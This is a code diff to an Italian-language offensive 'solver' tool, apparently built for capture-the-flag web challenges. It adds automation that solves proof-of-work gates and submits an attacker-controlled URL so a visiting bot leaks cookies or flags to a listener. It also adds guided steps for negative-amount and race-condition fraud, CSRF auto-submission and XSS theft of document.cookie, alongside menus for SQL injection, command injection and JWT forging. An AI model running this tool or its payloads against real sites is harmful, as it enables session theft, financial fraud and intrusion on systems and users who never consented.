@@ -766,6 +766,95 @@ def _attack_logic(start, inv, got):
     return got
 
 
+# --- POW live: risolve e invia dal vivo (automatizza l'unico pezzo auto di un gate POW) ---
+_URL_RE = re.compile(r'(?i)(^url$|link|callback|website|^cv$|redirect|href)')
+
+
+def _pow_field_of(inv):
+    for f in inv["forms"]:
+        for n, _, _ in f["fields"]:
+            if n and re.search(r'(?i)(pow|proof|nonce|hashcash)', n):
+                return f, n
+    return None, None
+
+
+def _pow_prefix(form):
+    """Legge il prefisso/token POW corrente dalla pagina del form (cambia ad ogni GET)."""
+    _, _, bb, _ = http(form["action"], note="pow: leggo prefisso")
+    m = re.search(r'(?i)(?:pow|proof)\D{0,25}?([0-9a-f]{3,16})',
+                  (_page_text(bb) or "") + " " + (bb or ""))
+    return m.group(1) if m else None
+
+
+def _pow_nonce(tok, scheme):
+    """Trova un nonce per lo schema dato (sha256)."""
+    import hashlib
+    for i in range(20_000_000):
+        s = str(i)
+        h = hashlib.sha256((tok + s if scheme == "hashcash" else s).encode()).hexdigest()
+        if (h.endswith(tok) if scheme == "suf" else
+                h.startswith(tok) if scheme == "pre" else h.startswith("0" * len(tok))):
+            return s
+    return None
+
+
+def _pow_submit(form, pf, scheme, extra):
+    """Atomico: legge il prefisso, risolve con lo schema e invia (pf + altri campi)."""
+    tok = _pow_prefix(form)
+    if not tok:
+        return None, None, ""
+    n = _pow_nonce(tok, scheme)
+    if not n:
+        return tok, None, ""
+    data = {k: v for k, _, v in form["fields"] if k}
+    data[pf] = n
+    data.update(extra)
+    _, _, bb, _ = _submit(form, data, f"pow {scheme}")
+    return tok, n, (bb or "")
+
+
+def _pow_scheme(form, pf):
+    """Capisce lo schema POW: prova suf/pre/hashcash finche' il server non dice 'errata'."""
+    for scheme in ("suf", "pre", "hashcash"):
+        _, n, bb = _pow_submit(form, pf, scheme, {})
+        if n and "errata" not in bb.lower():
+            return scheme
+    return None
+
+
+def t_oob(site=None, myurl=None):
+    """OOB automatizzato (bot visita un tuo URL, dietro POW): registra/accede, trova il
+    form con campo pow+url, CAPISCE lo schema POW, lo risolve dal vivo e invia il TUO
+    url. Il bot poi apre il tuo listener: la flag arriva li' (log/cookie/CSRF/XSS)."""
+    site = site or ask("URL del sito (col form 'manda un link'): ")
+    myurl = myurl or ask("Il TUO url raggiungibile dal bot (es. http://1.2.3.4:8000/x): ")
+    if not site:
+        return
+    if not re.match(r'^https?://', site):
+        site = "http://" + site
+    _cj.clear()
+    SEEN.clear()
+    AUTHED.clear()
+    got = set()
+    attack_login_flow(site, inventory(crawl(site)[0]), got)   # registra+accede se serve
+    form, pf = _pow_field_of(AUTHED or inventory(crawl(site)[0]))
+    if not form:
+        print("[-] nessun form con campo POW+url trovato (loggato?).")
+        return
+    print(f"[*] form: {form['action']}  (campo pow: {pf})")
+    scheme = _pow_scheme(form, pf)
+    if not scheme:
+        print("[-] schema POW non riconosciuto: usa lo snippet manuale (pista logica/gate).")
+        return
+    urlf = next((n for n, _, _ in form["fields"] if n and _URL_RE.search(n)), None)
+    tok, n, bb = _pow_submit(form, pf, scheme, {urlf: myurl} if urlf else {})
+    print(f"[+] POW ok (schema={scheme}, prefix={tok}, nonce={n}); inviato url={myurl}")
+    print(f"    risposta server: {_logic_signal(bb) or 'inviato'}")
+    print("    ora tieni aperto il listener e aspetta il bot:")
+    print("      python3 -m http.server 8000      # sul TUO host (poi esponilo: IP lab / tunnel)")
+    print("    quando il bot apre il link -> dai log ricavi cookie/flag, o scatta la CSRF/XSS.")
+
+
 def attack_inject(inv, got):
     """Command injection su parametri di query E su campi di form tipo cmd/host/ip.
     Prova a leggere /flag con payload diretti e bypass (TAB per lo spazio, quote-removal
@@ -2397,45 +2486,44 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
     _oob = _oob_signal(_txt) or any(re.search(r'(?i)(^url$|link|callback|website|^cv$)', n)
                                     for n in _fields)
     if _money or _has_pow or _oob:
-        term, py, chrome = [], [], []
+        steps = []
         if _money:
-            f, n = _money[0]
-            act = f["action"]
-            term += [f"# campo tipo importo/quantita': '{n}' -> prova la LOGICA (non injection)",
-                     _form_curl(f, lambda nm, ty, v, n=n: "-1" if nm == n else v)
-                     + "   (NEGATIVO: spesso ti accredita invece di addebitare)",
-                     _form_curl(f, lambda nm, ty, v, n=n: "0" if nm == n else v) + "   (zero/gratis)",
-                     _form_curl(f, lambda nm, ty, v, n=n: "999999999" if nm == n else v) + "   (overflow)",
-                     f"./solver race '{act}'   (doppio invio in parallelo: race / doppia spesa)",
-                     "  nota: se 'non puoi inviare a te stesso', registra un 2o conto e usalo "
-                     "come destinatario (il negativo spesso accredita il mittente)"]
-            chrome.append(f"prova {n} = -1, 0, 999999999; poi invia 2 volte rapidamente (race)")
+            act = _money[0][0]["action"]
+            steps += ["LOGICA IMPORTI (bank/shop/voting): il solver prova gia' negativo/zero/"
+                      "overflow e la race, e stampa la risposta del server per ognuno (sopra).",
+                      "  se blocca il negativo verso te stesso: registra un 2o conto e mandagli "
+                      "un importo NEGATIVO (spesso accredita il mittente).",
+                      f"  race / doppia spesa:   ./solver race '{act}'"]
         if _has_pow:
-            _tv = _tok or "PREFISSO"   # se vuoto: leggilo dalla pagina ('pow: xxxxx')
-            term.append(f"# gate PROOF-OF-WORK (token '{_tv}'): calcola il nonce e invialo col form")
-            if not _tok:
-                term.append("  (leggi il prefisso corrente dalla pagina e mettilo in 'tok')")
-            py += ["import hashlib",
-                   f"tok = '{_tv}'",
-                   "def solve(mode):",
-                   "    for i in range(10**8):",
-                   "        n = str(i)",
-                   "        h = hashlib.sha256((tok + n if mode == 'hashcash' else n).encode()).hexdigest()",
-                   "        if {'suf': h.endswith(tok), 'pre': h.startswith(tok),",
-                   "             'hashcash': h.startswith('0' * len(tok))}[mode]:",
-                   "            return n",
-                   "for mode in ('suf', 'pre', 'hashcash'):   # suf = sha256(N) FINISCE col token",
-                   "    print(mode, '=', solve(mode))         # prova il nonce che NON da' 'Pow errata'",
-                   "# invia il nonce giusto nel campo 'pow' insieme agli altri campi del form"]
+            steps += ["GATE PROOF-OF-WORK: da risolvere prima di inviare il form.",
+                      "  il solver riconosce lo schema sha256 e lo risolve dal vivo (vedi [AUTO])."]
         if _oob:
-            term += ["# OOB: l'app VISITA un URL che dai tu (bot/XSS/SSRF). Headless non basta:",
-                     "python3 -m http.server 8000        # sul TUO host raggiungibile",
-                     "# poi invia come URL  http://TUO_IP:8000/x  e guarda i log: arriva il bot (cookie/flag)",
-                     "# se devi rubare dati del bot loggato: una pagina che fa fetch e te li rimanda"]
-            chrome.append("dai un URL tuo raggiungibile e leggi i log del listener (cookie/flag del bot)")
+            steps += ["BOT / OOB: l'app apre un URL che fornisci TU (headless non basta: serve un "
+                      "tuo host raggiungibile dal bot).",
+                      "  1) avvia il listener:   python3 -m http.server 8000   (poi esponilo: IP "
+                      "del lab o un tunnel) e prendi l'URL pubblico",
+                      f"  2) fai tutto in un colpo:   ./solver oob '{start}' http://TUO_HOST:8000/x",
+                      "     (registra+accede, risolve la POW e invia il tuo URL)",
+                      "  3) guarda i log del listener: quando il bot apre il link ricavi cookie/flag;",
+                      "     oppure la tua pagina fa una CSRF (auto-invio di un form sensibile "
+                      "dall'admin), o un XSS che ruba document.cookie se non c'e' CSP."]
+
+        def _gate_run(got, _m=_money, _p=_has_pow):
+            if _m:
+                _attack_logic(start, inv, got)
+            if not got and _p:
+                fpow, pf = _pow_field_of(inv)
+                if fpow:
+                    sch = _pow_scheme(fpow, pf)
+                    if sch:
+                        print(f"      [AUTO] POW: schema riconosciuto = '{sch}'. "
+                              f"Automatizza tutto con:  ./solver oob '{start}' <TUO_URL>")
+                    else:
+                        print("      [AUTO] POW: schema non riconosciuto dal vivo (vedi i passi).")
+            return got
+
         alts.insert(0, {"t": "Logica di business / gate (soldi, POW, link visitato da un bot)",
-            "term": term, "py": py, "chrome": chrome,
-            "run": (lambda got: _attack_logic(start, inv, got)) if _money else None})
+            "steps": steps, "term": [], "py": [], "chrome": [], "run": _gate_run})
 
     if inv["params"]:
         (bu, k), pv = next(iter(inv["params"].items()))
@@ -2519,6 +2607,17 @@ _CMD0 = ("curl", "./solver", "echo", "for", "grep", "python3", "base64", "mount"
 def _print_alt(i, a):
     """Passi dell'alternativa scelta: Terminale e Chrome DevTools, pronti da incollare."""
     print(f"\n--- {i}) {a['t']} ---")
+    if a.get("steps"):
+        print("  RICETTA GUIDATA (passo-passo):")
+        k = 0
+        for s in a["steps"]:
+            if s.startswith("  "):
+                print(f"       {s.strip()}")
+            else:
+                k += 1
+                print(f"    {k}. {s}")
+        if not (a.get("term") or a.get("py") or a.get("chrome")):
+            return
     print("  TERMINALE (copia-incolla):")
     for s in a["term"]:
         pre = "$ " if (s.split() or [""])[0] in _CMD0 else "  "
@@ -3573,6 +3672,7 @@ TOOLS = [
     ("jwt", "JWT: decodifica e riforgia (none / HS256)", t_jwt),
     ("cookie", "Cookie / Session / JWT", t_cookie),
     ("race", "Race Condition / Timing", t_race),
+    ("oob", "OOB/bot: risolve la POW e invia il tuo URL (bot-visita-link)", t_oob),
     ("decode", "Decoder / Encoder", t_decoder),
     ("recon", "Recon / Information Disclosure", t_recon),
     ("scan", "Network Scan (TCP)", t_scan),
@@ -3601,6 +3701,7 @@ HINTS = {
     "redir": "ti rimbalza con 3xx: vedi ogni hop e cosa c'e' nel mezzo",
     "brute": "login o PIN: prova una lista / tutti i PIN",
     "race": "la stessa azione ripetuta in parallelo (race condition)",
+    "oob": "challenge 'bot visita il tuo link': risolve la POW e invia il tuo URL, poi aspetti il bot sul tuo listener",
     "decode": "stringa codificata (base64 annidato, hex, rot13, url)",
     "harden": "esercizi di hardening: comandi Debian + GENERA lo script bash di consegna (g)",
     "audit": "fotografa la sicurezza del sistema (SUID, sudo, porte, docker...) senza toccare nulla",
@@ -3613,7 +3714,7 @@ GROUPS = [
     ("Injection", ["sqli", "cmdi", "lfi"]),
     ("SSRF / XSS / CSRF", ["ssrf", "xss", "csrf"]),
     ("Sessioni e token", ["cookie", "jwt"]),
-    ("Logica, richieste, brute", ["req", "redir", "brute", "race", "decode"]),
+    ("Logica, richieste, brute", ["req", "redir", "brute", "race", "oob", "decode"]),
     ("Hardening di sistema", ["harden", "audit"]),
     ("Scenari non coperti (script-base guidati)", ["scenari"]),
 ]
@@ -3685,6 +3786,7 @@ def usage():
     print("     ./solver es [n]          genera lo script di consegna dell'esercizio n (lista se senza n)")
     print("     ./solver audit           audit read-only del sistema (SUID, sudo, porte, docker...)")
     print("     ./solver scenari [n]     genera lo script-base guidato di uno scenario non coperto")
+    print("     ./solver oob <sito> <tuo-url>   bot-visita-link: risolve la POW e invia il tuo URL")
     print("     ./solver <tool> [url]    un tool singolo")
     for cat, names in GROUPS:
         print(f"\n {cat}")
